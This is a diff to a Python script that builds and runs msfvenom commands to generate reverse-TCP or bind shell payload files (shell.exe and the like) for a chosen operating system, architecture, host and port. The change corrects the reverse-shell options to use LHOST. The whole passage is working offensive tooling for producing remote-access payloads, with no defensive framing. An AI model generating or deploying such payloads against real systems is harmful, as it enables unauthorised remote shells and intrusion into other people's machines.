@@ -127,17 +127,26 @@ else:
     file_format = "exe"
 
 # Build the final msfvenom with the selected operating system, architecture, payload, host, and port and output file.
-command_debug = f"msfvenom -p {operating_system}{architecture}{payload} RHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
 
 print("Generating shell...")
 
 # Execute the command to generate the payload file.
-command = [
-    "msfvenom",
-    "-p", f"{operating_system}{architecture}{payload}",
-    "RHOST=" + ip,
-    "LPORT=" + str(port),
-    "-f", file_format
+if payload == "shell_reverse_tcp":
+    command_debug = f"msfvenom -p {operating_system}{architecture}{payload} LHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
+    command = [
+        "msfvenom",
+        "-p", f"{operating_system}{architecture}{payload}",
+        "LHOST=" + ip,
+        "LPORT=" + str(port),
+        "-f", file_format
+    ]
+else:
+    command_debug = f"msfvenom -p {operating_system}{architecture}{payload} LPORT={port} -f {file_format} > shell.{file_format}"
+    command = [
+        "msfvenom",
+        "-p", f"{operating_system}{architecture}{payload}",
+        "LPORT=" + str(port),
+        "-f", file_format
 ]
 
 with open(f"shell.{file_format}", "wb") as output:
